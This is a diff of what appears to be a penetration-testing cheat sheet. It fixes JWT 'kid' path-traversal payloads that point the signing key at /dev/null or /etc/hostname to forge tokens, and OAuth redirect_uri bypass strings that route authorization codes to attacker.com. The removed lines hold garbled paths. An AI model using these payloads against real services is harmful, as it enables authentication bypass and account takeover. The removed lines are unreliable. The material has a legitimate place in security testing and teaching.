@@ -44,7 +44,7 @@ header = {
 
 header = {
     "alg": "HS256",
-    "kid": "/opt/artex/CkSKILLS//opt/artex/CkSKILLS/dev/null"  # 空文件作为密钥
+    "kid": "../../../../../../dev/null"  # 空文件作为密钥
 }
 
 header = {
@@ -508,12 +508,12 @@ Result: HMAC key = `'attacker_controlled_key'` → forge any payload signed with
 
 ### kid Path Traversal (file read)
 ```json
-{"alg":"HS256","kid":"/opt/artex/CkSKILLS/../dev/null"}
+{"alg":"HS256","kid":"../../../../dev/null"}
 ```
 Server reads `/dev/null` as key → empty string → sign token with empty HMAC.
 
 ```json
-{"alg":"HS256","kid":"/opt/artex/CkSKILLS/../etc/hostname"}
+{"alg":"HS256","kid":"../../../../etc/hostname"}
 ```
 Server reads hostname as key → forge tokens signed with hostname string.
 
@@ -571,7 +571,7 @@ Authorization codes are sent to `redirect_uri`. If validation is weak:
 ### Open Redirect in redirect_uri
 ```
 Original: redirect_uri=https://target.com/callback
-Attack:   redirect_uri=https://target.com/callback//opt/artex/CkSKILLS/attacker.com
+Attack:   redirect_uri=https://target.com/callback/../../../attacker.com
           redirect_uri=https://attacker.com.target.com/callback
           redirect_uri=https://target.com@attacker.com/callback
 ```
